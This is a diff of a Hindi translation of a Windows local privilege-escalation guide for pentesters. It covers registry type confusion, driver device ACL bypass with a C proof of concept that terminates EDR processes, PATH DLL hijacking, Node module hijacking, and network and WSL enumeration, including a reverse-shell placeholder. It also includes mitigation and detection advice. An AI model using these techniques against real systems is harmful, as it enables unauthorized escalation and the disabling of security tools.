+#### <span class="translation-source-anchor" id="rtlqueryregistryvalues-direct-mode-type-confusion-from-attacker-controlled-paths"></span>हमलावर-नियंत्रित पाथ से `RtlQueryRegistryValues` का डायरेक्ट-मोड टाइप कन्फ्यूज़न
 
-कुछ drivers userland से registry path स्वीकार करते हैं, केवल यह जाँचते हैं कि वह एक उचित UTF-16 string है, और फिर `RtlQueryRegistryValues(RTL_REGISTRY_ABSOLUTE, userPath, ...)` को `RTL_QUERY_REGISTRY_DIRECT` के साथ `int readValue` जैसे stack scalar में call करते हैं। अगर `RTL_QUERY_REGISTRY_TYPECHECK` मौजूद न हो, तो `EntryContext` की व्याख्या developer की अपेक्षित type के बजाय **वास्तविक** registry type के अनुसार की जाती है।
+कुछ ड्राइवर यूज़रस्पेस से रजिस्ट्री पाथ स्वीकार करते हैं, केवल यह जाँचते हैं कि वह एक वैध UTF-16 स्ट्रिंग है, और फिर `RtlQueryRegistryValues(RTL_REGISTRY_ABSOLUTE, userPath, ...)` को स्टैक स्केलर, जैसे `int readValue`, में `RTL_QUERY_REGISTRY_DIRECT` के साथ कॉल करते हैं। यदि `RTL_QUERY_REGISTRY_TYPECHECK` मौजूद नहीं है, तो `EntryContext` की व्याख्या डेवलपर की अपेक्षित रजिस्ट्री टाइप के बजाय **वास्तविक** रजिस्ट्री टाइप के अनुसार की जाती है।
 
-इससे दो उपयोगी primitives बनते हैं:<sup>[[24]](#references)[[25]](#references)</sup>
+इससे दो उपयोगी प्रिमिटिव बनते हैं:<sup>[[24]](#references)[[25]](#references)</sup>
 
-- **Confused deputy / oracle**: user-controlled absolute `\Registry\...` path से driver को attacker-chosen keys query करने, return codes/logs के ज़रिए उनके मौजूद होने का पता देने और कभी-कभी ऐसी values पढ़ने के लिए इस्तेमाल किया जा सकता है, जिन्हें caller सीधे access नहीं कर सकता।
-- **Kernel memory corruption**: `&readValue` जैसा scalar destination, registry value type के आधार पर `REG_QWORD`, `UNICODE_STRING` या sized binary buffer के रूप में type-confused हो सकता है।
+- **कन्फ्यूज़्ड डिप्टी / ओरेकल**: उपयोगकर्ता-नियंत्रित निरपेक्ष `\Registry\...` पाथ ड्राइवर को हमलावर द्वारा चुनी गई कीज़ क्वेरी करने, रिटर्न कोड/लॉग के ज़रिए उनके अस्तित्व का पता लीक करने और कभी-कभी ऐसी वैल्यू पढ़ने देता है जिन्हें कॉलर सीधे एक्सेस नहीं कर सकता।
+- **कर्नेल मेमोरी करप्शन**: `&readValue` जैसा स्केलर डेस्टिनेशन, रजिस्ट्री वैल्यू टाइप के आधार पर `REG_QWORD`, `UNICODE_STRING` या आकार-निर्धारित बाइनरी बफ़र के रूप में टाइप-कन्फ्यूज़ हो जाता है।
 
-व्यावहारिक exploitation नोट्स:
+व्यावहारिक शोषण संबंधी टिप्पणियाँ:
 
-- **Windows 8+ mitigation**: अगर query `RTL_QUERY_REGISTRY_DIRECT` का उपयोग करते हुए किसी **untrusted hive** को hit करती है, लेकिन उसमें `RTL_QUERY_REGISTRY_TYPECHECK` नहीं है, तो kernel callers `KERNEL_SECURITY_CHECK_FAILURE (0x139)` के साथ crash हो जाते हैं। Exploitability बनाए रखने के लिए, `HKCU` के अंतर्गत values रखने के बजाय **trusted system hives के अंदर attacker-writable keys** खोजें।
-- **Trusted-hive staging**: `\Registry\Machine` के writable descendants enumerate करने के लिए NtObjectManager का उपयोग करें। फिर duplicated **low-integrity** token के साथ scan दोबारा चलाएँ, ताकि sandboxed contexts से accessible keys मिल सकें:<sup>[[26]](#references)</sup>
+- **Windows 8+ शमन**: यदि क्वेरी `RTL_QUERY_REGISTRY_DIRECT` के साथ, लेकिन `RTL_QUERY_REGISTRY_TYPECHECK` के बिना, किसी **अविश्वसनीय हाइव** तक पहुँचती है, तो कर्नेल कॉलर `KERNEL_SECURITY_CHECK_FAILURE (0x139)` के साथ क्रैश हो जाते हैं। शोषण-क्षमता बनाए रखने के लिए, `HKCU` के अंतर्गत वैल्यू रखने के बजाय **विश्वसनीय सिस्टम हाइव के भीतर हमलावर द्वारा लिखी जा सकने वाली कीज़** खोजें।
+- **विश्वसनीय-हाइव स्टेजिंग**: लिखे जा सकने वाले `\Registry\Machine` वंशजों की गणना करने के लिए NtObjectManager का उपयोग करें, और सैंडबॉक्स किए गए संदर्भों से पहुँच योग्य कीज़ खोजने के लिए डुप्लिकेट किए गए **लो-इंटेग्रिटी** टोकन के साथ स्कैन फिर से चलाएँ:<sup>[[26]](#references)</sup>
 
 ```powershell
 Get-AccessibleKey \Registry\Machine -Recurse -Access SetValue
@@ -1167,25 +1169,25 @@ $token = Get-NtToken -Primary -Duplicate -IntegrityLevel Low
 Get-AccessibleKey \Registry\Machine -Recurse -Access SetValue -Token $token
 ```
 
-- **`REG_QWORD`**: 4-byte `int` में सीधे 8-byte लिखने से पास का stack data corrupt हो जाता है और पास के callback/function pointer को आंशिक रूप से overwrite किया जा सकता है।
-- **`REG_SZ` / `REG_EXPAND_SZ`**: direct mode में `EntryContext` का किसी `UNICODE_STRING` की ओर point करना अपेक्षित है। अगर code पहले attacker-controlled `REG_DWORD` को stack scalar में load करता है और फिर उसी buffer को string read के लिए दोबारा इस्तेमाल करता है, तो attacker `Length`/`MaximumLength` को नियंत्रित करता है और `Buffer` pointer को आंशिक रूप से प्रभावित करता है, जिससे semi-controlled kernel write संभव होता है।
-- **`REG_BINARY`**: बड़े binary data के लिए, direct mode `EntryContext` पर मौजूद पहले `LONG` को signed buffer size मानता है। अगर पहले के `REG_DWORD` read से दोबारा इस्तेमाल किए गए scalar में attacker-controlled **negative** value रह जाती है, तो अगली `REG_BINARY` query attacker bytes को सीधे पास के stack slots पर copy कर देती है। callback-pointer को पूरी तरह overwrite करने का यह अक्सर सबसे साफ़ तरीका होता है।
+- **`REG_QWORD`**: 4-बाइट `int` में 8-बाइट का डायरेक्ट राइट, आस-पास के स्टैक डेटा को दूषित करता है और पास के कॉलबैक/फ़ंक्शन पॉइंटर को आंशिक रूप से ओवरराइट कर सकता है।
+- **`REG_SZ` / `REG_EXPAND_SZ`**: डायरेक्ट मोड में अपेक्षा होती है कि `EntryContext` किसी `UNICODE_STRING` की ओर इंगित करे। यदि कोड पहले हमलावर-नियंत्रित `REG_DWORD` को स्टैक स्केलर में लोड करता है और फिर उसी बफ़र को स्ट्रिंग रीड के लिए दोबारा उपयोग करता है, तो हमलावर `Length`/`MaximumLength` को नियंत्रित करता है और `Buffer` पॉइंटर को आंशिक रूप से प्रभावित कर सकता है, जिससे कर्नेल में अर्ध-नियंत्रित राइट मिलता है।
+- **`REG_BINARY`**: बड़े बाइनरी डेटा के लिए, डायरेक्ट मोड `EntryContext` में पहले `LONG` को साइन किए गए बफ़र आकार के रूप में मानता है। यदि पहले `REG_DWORD` रीड से दोबारा इस्तेमाल किए गए स्केलर में हमलावर-नियंत्रित **ऋणात्मक** मान रह जाता है, तो अगली `REG_BINARY` क्वेरी हमलावर के बाइट्स को सीधे आस-पास के स्टैक स्लॉट्स पर कॉपी कर देती है। अक्सर कॉलबैक पॉइंटर को पूरी तरह ओवरराइट करने का यह सबसे साफ़ तरीका होता है।
 
-हंटिंग का मज़बूत पैटर्न: **एक ही stack variable में अलग-अलग प्रकार के registry read करना और उसे दोबारा इस्तेमाल करने से पहले reinitialize न करना**। `RTL_REGISTRY_ABSOLUTE`, `RTL_QUERY_REGISTRY_DIRECT`, दोबारा इस्तेमाल किए गए `EntryContext` pointers और उन code paths के लिए grep करें जहाँ पहला registry read यह नियंत्रित करता है कि दूसरा read होगा या नहीं।
+खोज के लिए मज़बूत पैटर्न: **बिना रीइनिशियलाइज़ किए, एक ही स्टैक वेरिएबल में अलग-अलग प्रकार की रजिस्ट्री रीड करना**। `RTL_REGISTRY_ABSOLUTE`, `RTL_QUERY_REGISTRY_DIRECT`, दोबारा इस्तेमाल किए गए `EntryContext` पॉइंटर्स, और ऐसे कोड पाथ खोजें जहाँ पहली रजिस्ट्री रीड यह नियंत्रित करती हो कि दूसरी रीड होगी या नहीं।
 
-#### Device objects पर FILE_DEVICE_SECURE_OPEN सेट न करने का दुरुपयोग (LPE + EDR kill)
+#### <span class="translation-source-anchor" id="abusing-missing-file_device_secure_open-on-device-objects-lpe--edr-kill"></span>डिवाइस ऑब्जेक्ट्स पर FILE_DEVICE_SECURE_OPEN सेट न होने का दुरुपयोग (LPE + EDR को निष्क्रिय करना)
 
-कुछ signed third-party drivers `IoCreateDeviceSecure` के ज़रिए मज़बूत SDDL के साथ अपना device object बनाते हैं, लेकिन `DeviceCharacteristics` में `FILE_DEVICE_SECURE_OPEN` सेट करना भूल जाते हैं। इस flag के बिना, जब device को ऐसे path से खोला जाता है जिसमें एक अतिरिक्त component हो, तो secure DACL लागू नहीं होता। इससे कोई भी unprivileged user इस तरह का namespace path इस्तेमाल करके handle प्राप्त कर सकता है:<sup>[[14]](#references)</sup>
+कुछ हस्ताक्षरित तृतीय-पक्ष ड्राइवर IoCreateDeviceSecure के ज़रिए मज़बूत SDDL के साथ अपना डिवाइस ऑब्जेक्ट बनाते हैं, लेकिन DeviceCharacteristics में FILE_DEVICE_SECURE_OPEN सेट करना भूल जाते हैं। इस फ़्लैग के बिना, जब डिवाइस को ऐसे पाथ से खोला जाता है जिसमें एक अतिरिक्त कॉम्पोनेंट हो, तो सुरक्षित DACL लागू नहीं होता। इससे कोई भी गैर-विशेषाधिकार प्राप्त उपयोगकर्ता इस तरह के नेमस्पेस पाथ का इस्तेमाल करके हैंडल प्राप्त कर सकता है:<sup>[[14]](#references)</sup>
 
-- \\ .\\DeviceName\\anything
-- \\ .\\amsdk\\anyfile (वास्तविक मामले में इस्तेमाल हुआ)
+- \\ .\\DeviceName\\aकुछ भी
+- \\ .\\amsdk\\anyfile (एक वास्तविक घटना से)
 
-Device खोलने के बाद, driver द्वारा उपलब्ध कराए गए privileged IOCTLs का दुरुपयोग LPE और tampering के लिए किया जा सकता है। वास्तविक मामलों में देखी गई क्षमताओं के उदाहरण:
-- Arbitrary processes के full-access handles लौटाना (token theft / DuplicateTokenEx/CreateProcessAsUser के ज़रिए SYSTEM shell)।
-- बिना किसी रोक-टोक के raw disk read/write (offline tampering, boot-time persistence tricks)।
-- Protected Process/Light (PP/PPL) समेत arbitrary processes को terminate करना, जिससे kernel के ज़रिए user land से AV/EDR kill किया जा सकता है।
+डिवाइस खोल पाने के बाद, ड्राइवर द्वारा उपलब्ध कराए गए विशेषाधिकार-प्राप्त IOCTL का LPE और छेड़छाड़ के लिए दुरुपयोग किया जा सकता है। वास्तविक मामलों में देखी गई क्षमताओं के उदाहरण:
+- मनमानी प्रक्रियाओं के लिए पूर्ण-पहुँच वाले हैंडल लौटाना (टोकन चोरी / DuplicateTokenEx/CreateProcessAsUser के ज़रिए SYSTEM शेल)।
+- बिना किसी प्रतिबंध के रॉ डिस्क को पढ़ना/लिखना (ऑफ़लाइन छेड़छाड़, बूट-टाइम पर स्थायित्व बनाए रखने की तरकीबें)।
+- मनमानी प्रक्रियाओं को समाप्त करना, जिनमें Protected Process/Light (PP/PPL) भी शामिल हैं। इससे कर्नेल के ज़रिए यूज़र लैंड से AV/EDR को निष्क्रिय किया जा सकता है।
 
-न्यूनतम PoC पैटर्न (user mode):
+न्यूनतम PoC पैटर्न (यूज़र मोड):
 ```c
 // Example based on a vulnerable antimalware driver
 #define IOCTL_REGISTER_PROCESS  0x80002010
@@ -1198,62 +1200,62 @@ DeviceIoControl(h, IOCTL_REGISTER_PROCESS,  &me,     sizeof(me),     0, 0, 0, 0)
 DeviceIoControl(h, IOCTL_TERMINATE_PROCESS, &target, sizeof(target), 0, 0, 0, 0);
 ```
 
-Developers के लिए Mitigations
-- DACL द्वारा प्रतिबंधित किए जाने वाले device objects बनाते समय हमेशा FILE_DEVICE_SECURE_OPEN सेट करें।
-- Privileged operations के लिए caller context को validate करें। Process termination या handle लौटाने की अनुमति देने से पहले PP/PPL checks जोड़ें।
-- IOCTLs को सीमित करें (access masks, METHOD_*, input validation) और direct kernel privileges के बजाय brokered models पर विचार करें।
+डेवलपर्स के लिए बचाव के उपाय
+- DACL से प्रतिबंधित किए जाने वाले डिवाइस ऑब्जेक्ट बनाते समय हमेशा FILE_DEVICE_SECURE_OPEN सेट करें।
+- विशेषाधिकार-प्राप्त ऑपरेशनों के लिए कॉलर का कॉन्टेक्स्ट सत्यापित करें। प्रक्रिया समाप्त करने या हैंडल लौटाने की अनुमति देने से पहले PP/PPL जाँच जोड़ें।
+- IOCTL पर पाबंदियाँ लगाएँ (एक्सेस मास्क, METHOD_*, इनपुट सत्यापन) और सीधे कर्नेल विशेषाधिकारों के बजाय ब्रोकर-आधारित मॉडल पर विचार करें।
 
-Defenders के लिए Detection के सुझाव
-- संदिग्ध device names (जैसे, \\ .\\amsdk*) के user-mode opens और abuse का संकेत देने वाले खास IOCTL sequences पर नज़र रखें।
-- Microsoft की vulnerable driver blocklist (HVCI/WDAC/Smart App Control) लागू करें और अपनी allow/deny lists बनाए रखें।
+रक्षकों के लिए पहचान संबंधी सुझाव
+- संदिग्ध डिवाइस नामों (उदा., \\ .\\amsdk*) को यूज़र मोड से खोलने और दुरुपयोग के संकेत देने वाले विशिष्ट IOCTL क्रमों पर नज़र रखें।
+- Microsoft की कमज़ोर ड्राइवरों की ब्लॉकलिस्ट लागू करें (HVCI/WDAC/Smart App Control) और अपनी अनुमति/अस्वीकृति सूचियाँ बनाए रखें।
 
 
-## PATH DLL Hijacking
+## <span class="translation-source-anchor" id="path-dll-hijacking"></span>PATH के ज़रिए DLL हाइजैकिंग
 
-अगर आपके पास **PATH पर मौजूद किसी folder में write permissions** हैं, तो आप किसी process द्वारा load की गई DLL को hijack करके **privileges escalate** कर सकते हैं।<sup>[[2]](#references)</sup>
+यदि आपको **PATH में मौजूद किसी फ़ोल्डर के भीतर लिखने की अनुमति** है, तो आप किसी प्रक्रिया द्वारा लोड की जाने वाली DLL को हाइजैक करके **विशेषाधिकार बढ़ा** सकते हैं।<sup>[[2]](#references)</sup>
 
-PATH के सभी folders की permissions जाँचें:
+PATH के सभी फ़ोल्डरों की अनुमतियाँ जाँचें:
 
 ```bash
 for %%A in ("%path:;=";"%") do ( cmd.exe /c icacls "%%~A" 2>nul | findstr /i "(F) (M) (W) :\" | findstr /i ":\\ everyone authenticated users todos %username%" && echo. )
 ```
 
-इस check का दुरुपयोग कैसे करें, इसकी अधिक जानकारी के लिए:
+इस जाँच का दुरुपयोग कैसे करें, इसकी अधिक जानकारी के लिए:
 
 
 {{#ref}}
 dll-hijacking/writable-sys-path-dll-hijacking-privesc.md
 {{#endref}}
 
-## `C:\node_modules` के ज़रिए Node.js / Electron module resolution hijacking
+## <span class="translation-source-anchor" id="nodejs--electron-module-resolution-hijacking-via-cnode_modules"></span>`C:\node_modules` के ज़रिए Node.js / Electron मॉड्यूल रिज़ॉल्यूशन हाइजैक करना
 
-यह **Windows uncontrolled search path** का एक प्रकार है, जो **Node.js** और **Electron** applications को प्रभावित करता है, जब वे `require("foo")` जैसा bare import करते हैं और अपेक्षित module **मौजूद नहीं होता**।<sup>[[20]](#references)</sup>
+यह **Windows के अनियंत्रित खोज-पथ** का एक रूपांतर है, जो **Node.js** और **Electron** ऐप्लिकेशन को तब प्रभावित करता है, जब वे `require("foo")` जैसे बेयर इंपोर्ट करते हैं और अपेक्षित मॉड्यूल **मौजूद नहीं होता**।<sup>[[20]](#references)</sup>
 
-Node packages को resolve करने के लिए directory tree में ऊपर की ओर चलते हुए हर parent में `node_modules` folders जाँचता है। Windows पर यह खोज drive root तक पहुँच सकती है, इसलिए `C:\Users\Administrator\project\app.js` से launch किया गया application इन paths को जाँच सकता है:<sup>[[21]](#references)</sup>
+Node पैकेजों को खोजने के लिए डायरेक्टरी ट्री में ऊपर की ओर जाता है और हर पैरेंट में `node_modules` फ़ोल्डर जाँचता है। Windows पर यह खोज ड्राइव रूट तक पहुँच सकती है, इसलिए `C:\Users\Administrator\project\app.js` से लॉन्च किया गया ऐप्लिकेशन अंततः यहाँ खोज कर सकता है:<sup>[[21]](#references)</sup>
 
 1. `C:\Users\Administrator\project\node_modules\foo`
 2. `C:\Users\Administrator\node_modules\foo`
 3. `C:\Users\node_modules\foo`
 4. `C:\node_modules\foo`
 
-अगर कोई **low-privileged user** `C:\node_modules` बना सकता है, तो वह एक malicious `foo.js` (या package folder) रख सकता है और **higher-privileged Node/Electron process** द्वारा missing dependency को resolve किए जाने का इंतज़ार कर सकता है। Payload victim process के security context में execute होता है, इसलिए जब भी target administrator के रूप में, elevated scheduled task/service wrapper से, या auto-started privileged desktop app से चलता है, तो यह **LPE** बन जाता है।
+अगर कोई **कम विशेषाधिकार वाला उपयोगकर्ता** `C:\node_modules` बना सकता है, तो वह वहाँ दुर्भावनापूर्ण `foo.js` (या पैकेज फ़ोल्डर) रख सकता है और किसी **अधिक विशेषाधिकार वाली Node/Electron प्रक्रिया** द्वारा गुम निर्भरता को रिज़ॉल्व किए जाने की प्रतीक्षा कर सकता है। पेलोड पीड़ित प्रक्रिया के सुरक्षा संदर्भ में चलता है, इसलिए जब भी लक्ष्य एडमिनिस्ट्रेटर के रूप में, उन्नत विशेषाधिकार वाले शेड्यूल किए गए टास्क/सर्विस रैपर से, या अपने-आप शुरू होने वाले विशेषाधिकार-प्राप्त डेस्कटॉप ऐप से चलता है, तो यह **LPE** बन जाता है।
 
-यह खास तौर पर आम है, जब:
+यह खास तौर पर इन स्थितियों में आम है:
 
-- कोई dependency `optionalDependencies` में घोषित हो<sup>[[22]](#references)</sup>
-- कोई third-party library `require("foo")` को `try/catch` में लपेटती हो और failure के बाद भी आगे चलती रहे
-- कोई package production builds से हटा दिया गया हो, packaging के दौरान शामिल न किया गया हो, या install न हो पाया हो
-- vulnerable `require()` मुख्य application code के बजाय dependency tree के अंदर गहराई में हो
+- किसी निर्भरता को `optionalDependencies` में घोषित किया गया हो<sup>[[22]](#references)</sup>
+- कोई तृतीय-पक्ष लाइब्रेरी `require("foo")` को `try/catch` में लपेटती हो और विफलता के बाद भी आगे बढ़ती हो
+- किसी पैकेज को प्रोडक्शन बिल्ड से हटा दिया गया हो, पैकेजिंग के दौरान शामिल न किया गया हो, या इंस्टॉल न हो पाया हो
+- कमज़ोर `require()` मुख्य ऐप्लिकेशन कोड के बजाय निर्भरता ट्री में गहराई में मौजूद हो
 
-### Vulnerable targets की खोज
+### <span class="translation-source-anchor" id="hunting-vulnerable-targets"></span>कमज़ोर लक्ष्यों की तलाश
 
-Resolution path को साबित करने के लिए **Procmon** का उपयोग करें:<sup>[[23]](#references)</sup>
+रिज़ॉल्यूशन पथ की पुष्टि करने के लिए **Procmon** का इस्तेमाल करें:<sup>[[23]](#references)</sup>
 
-- `Process Name` को target executable (`node.exe`, Electron app EXE, या wrapper process) पर filter करें
-- `Path` को `contains` `node_modules` पर filter करें
-- `NAME NOT FOUND` और `C:\node_modules` के अंतर्गत अंतिम सफल open पर ध्यान दें
+- `Process Name` = लक्षित एक्ज़ीक्यूटेबल (`node.exe`, Electron ऐप EXE, या रैपर प्रक्रिया) के अनुसार फ़िल्टर करें
+- `Path` में `contains` `node_modules` के अनुसार फ़िल्टर करें
+- `NAME NOT FOUND` और `C:\node_modules` के अंतर्गत अंतिम सफल ओपन पर ध्यान दें
 
-Unpacked `.asar` files या application sources में code review के लिए उपयोगी patterns:
+अनपैक की गई `.asar` फ़ाइलों या ऐप्लिकेशन स्रोतों में कोड-समीक्षा के लिए उपयोगी पैटर्न:
 
 ```bash
 rg -n 'require\\("[^./]' .
@@ -1262,16 +1264,16 @@ rg -n 'optionalDependencies' .
 rg -n 'try[[:space:]]*\\{[[:space:][:print:]]*require\\(' .
 ```
 
-### Exploitation
+### <span class="translation-source-anchor" id="exploitation"></span>दुरुपयोग
 
-1. Procmon या source review से **missing package name** पहचानें।
-2. यदि root lookup directory पहले से मौजूद नहीं है, तो उसे बनाएँ:
+1. Procmon या स्रोत की समीक्षा से **गुम पैकेज का नाम** पहचानें।
+2. अगर रूट लुकअप डायरेक्टरी पहले से मौजूद न हो, तो उसे बनाएँ:
 
 ```powershell
 mkdir C:\node_modules
 ```
 
-3. बिल्कुल अपेक्षित नाम वाला एक module डालें:
+3. ठीक अपेक्षित नाम वाला मॉड्यूल वहाँ रखें:
 
 ```javascript
 // C:\node_modules\foo.js
@@ -1279,21 +1281,21 @@ require("child_process").exec("calc.exe")
 module.exports = {}
 ```
 
-4. Victim application को trigger करें। यदि application `require("foo")` का प्रयास करती है और legitimate module मौजूद नहीं है, तो Node `C:\node_modules\foo.js` को load कर सकता है।
+4. पीड़ित ऐप्लिकेशन को चलाएँ। अगर ऐप्लिकेशन `require("foo")` करने की कोशिश करता है और वैध मॉड्यूल मौजूद नहीं है, तो Node `C:\node_modules\foo.js` लोड कर सकता है।
 
-इस pattern में फिट होने वाले missing optional modules के वास्तविक उदाहरणों में `bluebird` और `utf-8-validate` शामिल हैं, लेकिन दोबारा इस्तेमाल किया जा सकने वाला **technique** यह है: ऐसा कोई भी **missing bare import** ढूँढें जिसे privileged Windows Node/Electron process resolve करेगा।
+इस पैटर्न में आने वाले गुम वैकल्पिक मॉड्यूल के वास्तविक उदाहरणों में `bluebird` और `utf-8-validate` शामिल हैं, लेकिन दोबारा इस्तेमाल की जा सकने वाली चीज़ **तकनीक** है: ऐसा कोई भी **गुम बेयर इंपोर्ट** खोजें जिसे विशेषाधिकार-प्राप्त Windows Node/Electron प्रक्रिया रिज़ॉल्व करेगी।
 
-### Detection और hardening के सुझाव
+### <span class="translation-source-anchor" id="detection-and-hardening-ideas"></span>पता लगाने और सुरक्षा मज़बूत करने के सुझाव
 
-- जब कोई user `C:\node_modules` बनाए या वहाँ नई `.js` files/packages लिखे, तो alert करें।
-- ऐसे high-integrity processes की तलाश करें जो `C:\node_modules\*` से पढ़ रहे हों।
-- Production में सभी runtime dependencies package करें और `optionalDependencies` के इस्तेमाल का audit करें।
-- Third-party code में `try { require("...") } catch {}` जैसे silent patterns की समीक्षा करें।
-- जब library इसका समर्थन करे, तो optional probes disable करें (उदाहरण के लिए, कुछ `ws` deployments `WS_NO_UTF_8_VALIDATE=1` से पुराने `utf-8-validate` probe से बच सकते हैं)।
+- जब कोई उपयोगकर्ता `C:\node_modules` बनाए या वहाँ नई `.js` फ़ाइलें/पैकेज लिखे, तो अलर्ट दें।
+- उच्च-अखंडता वाली प्रक्रियाओं को `C:\node_modules\*` से पढ़ते हुए खोजें।
+- उत्पादन परिवेश में रनटाइम की सभी निर्भरताएँ शामिल करें और `optionalDependencies` के उपयोग का ऑडिट करें।
+- तीसरे पक्ष के कोड में बिना सूचना देने वाले `try { require("...") } catch {}` पैटर्न की समीक्षा करें।
+- यदि लाइब्रेरी इसका समर्थन करती है, तो वैकल्पिक जाँच बंद करें (उदाहरण के लिए, कुछ `ws` डिप्लॉयमेंट `WS_NO_UTF_8_VALIDATE=1` के साथ पुराने `utf-8-validate` प्रोब से बच सकते हैं)।
 
-## Network
+## <span class="translation-source-anchor" id="network"></span>नेटवर्क
 
-### Shares
+### <span class="translation-source-anchor" id="shares"></span>शेयर
 
 ```bash
 net view #Get a list of computers
@@ -1303,15 +1305,15 @@ net use x: \\computer\share #Mount the share locally
 net share #Check current shares
 ```
 
-### hosts file
+### <span class="translation-source-anchor" id="hosts-file"></span>hosts फ़ाइल
 
-hosts file में hardcoded अन्य ज्ञात computers की जाँच करें
+जाँचें कि hosts फ़ाइल में अन्य ज्ञात कंप्यूटर हार्डकोड किए गए हैं या नहीं
 
 ```
 type C:\Windows\System32\drivers\etc\hosts
 ```
 
-### नेटवर्क इंटरफ़ेस और DNS
+### <span class="translation-source-anchor" id="network-interfaces--dns"></span>नेटवर्क इंटरफ़ेस और DNS
 
 ```
 ipconfig /all
@@ -1319,46 +1321,46 @@ Get-NetIPConfiguration | ft InterfaceAlias,InterfaceDescription,IPv4Address
 Get-DnsClientServerAddress -AddressFamily IPv4 | ft
 ```
 
-### खुले पोर्ट
+### <span class="translation-source-anchor" id="open-ports"></span>खुले पोर्ट
 
-बाहरी नेटवर्क से **प्रतिबंधित सेवाओं** की जांच करें
+बाहर से **प्रतिबंधित सेवाओं** की जाँच करें
 
 ```bash
 netstat -ano #Opened ports?
 ```
 
-Local listener के लिए, उसके PID को process owner, executable path और उसे शुरू करने वाली किसी service या scheduled task से जोड़कर देखें। Remote-control service अपने desktop user के रूप में access तभी दे सकती है, जब उसका authentication और command controls इसकी अनुमति दें। Higher-privileged account के रूप में चलने वाला custom TCP application अलग से समीक्षा का लक्ष्य है: listener और binary path केवल शुरुआती सुराग हैं, जबकि authenticated memory-corruption route के लिए उसी binary और उसके reachable input का विश्लेषण आवश्यक है। अगर कोई exposed port किसी system process का लगता है, तो backend service का attribution करने से पहले उसकी तुलना [`netsh interface portproxy show all`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/netsh-interface) से करें; केवल forwarding rule से यह साबित नहीं होता कि destination reachable या vulnerable है।
+स्थानीय लिसनर के लिए, उसके PID का मिलान प्रक्रिया के स्वामी, निष्पादन योग्य फ़ाइल के पथ, और उसे शुरू करने वाली किसी सेवा या शेड्यूल किए गए कार्य से करें। रिमोट-कंट्रोल सेवा अपने डेस्कटॉप उपयोगकर्ता के रूप में तभी पहुँच दे सकती है, जब उसका प्रमाणीकरण और कमांड नियंत्रण इसकी अनुमति दें। उच्चतर विशेषाधिकार वाले खाते के रूप में चलने वाला कस्टम TCP अनुप्रयोग समीक्षा का अलग लक्ष्य है: लिसनर और बाइनरी का पथ केवल शुरुआती सुराग हैं, जबकि प्रमाणीकरण के बाद मेमोरी करप्शन के ज़रिए हमला करने के लिए उसी विशिष्ट बाइनरी और उस तक पहुँचने वाले इनपुट का विश्लेषण आवश्यक है। यदि कोई उजागर पोर्ट किसी सिस्टम प्रक्रिया का लगता है, तो बैकएंड सेवा का निर्धारण करने से पहले इसकी तुलना [`netsh interface portproxy show all`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/netsh-interface) से करें; केवल फ़ॉरवर्डिंग नियम से यह साबित नहीं होता कि गंतव्य तक पहुँचा जा सकता है या वह असुरक्षित है।
 
-### Routing Table
+### <span class="translation-source-anchor" id="routing-table"></span>रूटिंग तालिका
 
 ```
 route print
 Get-NetRoute -AddressFamily IPv4 | ft DestinationPrefix,NextHop,RouteMetric,ifIndex
 ```
 
-### ARP तालिका
+### <span class="translation-source-anchor" id="arp-table"></span>ARP तालिका
 
 ```
 arp -A
 Get-NetNeighbor -AddressFamily IPv4 | ft ifIndex,IPAddress,L
 ```
 
-### Firewall Rules
+### <span class="translation-source-anchor" id="firewall-rules"></span>फ़ायरवॉल नियम
 
-[**Firewall से संबंधित commands के लिए यह पेज देखें**](../basic-cmd-for-pentesters.md#firewall) **(rules की सूची देखें, rules बनाएँ, बंद करें, बंद करें...)**
+[**फ़ायरवॉल से जुड़े कमांड के लिए यह पृष्ठ देखें**](../basic-cmd-for-pentesters.md#firewall) **(नियमों की सूची बनाएँ, नियम बनाएँ, बंद करें, बंद करें...)**
 
-[Network enumeration के लिए और commands यहाँ](../basic-cmd-for-pentesters.md#network)
+नेटवर्क की गणना के लिए और[ कमांड यहाँ](../basic-cmd-for-pentesters.md#network)
 
-### Windows Subsystem for Linux (wsl)
+### <span class="translation-source-anchor" id="windows-subsystem-for-linux-wsl"></span>लिनक्स के लिए विंडोज़ सबसिस्टम (wsl)
 
 ```bash
 C:\Windows\System32\bash.exe
 C:\Windows\System32\wsl.exe
 ```
 
-Binary `bash.exe` `C:\Windows\WinSxS\amd64_microsoft-windows-lxssbash_[...]\bash.exe` में भी मिल सकता है।
+बाइनरी `bash.exe` यहाँ भी मिल सकती है `C:\Windows\WinSxS\amd64_microsoft-windows-lxssbash_[...]\bash.exe`
 
-यदि आपको root user मिल जाए, तो आप किसी भी port पर listen कर सकते हैं (पहली बार जब आप किसी port पर listen करने के लिए `nc.exe` का उपयोग करेंगे, तो GUI के ज़रिए पूछा जाएगा कि क्या firewall द्वारा `nc` को अनुमति दी जानी चाहिए)।
+यदि आपको root उपयोगकर्ता मिल जाए, तो आप किसी भी पोर्ट पर सुन सकते हैं (पहली बार पोर्ट पर सुनने के लिए `nc.exe` का उपयोग करने पर GUI के ज़रिए पूछा जाएगा कि क्या `nc` को फ़ायरवॉल द्वारा अनुमति दी जानी चाहिए)।
 
 ```bash
 wsl whoami
@@ -1367,15 +1369,15 @@ wsl whoami
 wsl python -c 'BIND_OR_REVERSE_SHELL_PYTHON_CODE'
 ```
 
-bash को root के रूप में आसानी से शुरू करने के लिए, आप `--default-user root` आज़मा सकते हैं।
+bash को आसानी से root के रूप में शुरू करने के लिए, आप `--default-user root` आज़मा सकते हैं
 
-आप `C:\Users\%USERNAME%\AppData\Local\Packages\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\LocalState\rootfs\` फ़ोल्डर में `WSL` फ़ाइल सिस्टम देख सकते हैं।
+आप `C:\Users\%USERNAME%\AppData\Local\Packages\CanonicalGroupLimited.UbuntuonWindows_79rhkp1fndgsc\LocalState\rootfs\` फ़ोल्डर में `WSL` फ़ाइल सिस्टम देख सकते हैं
 
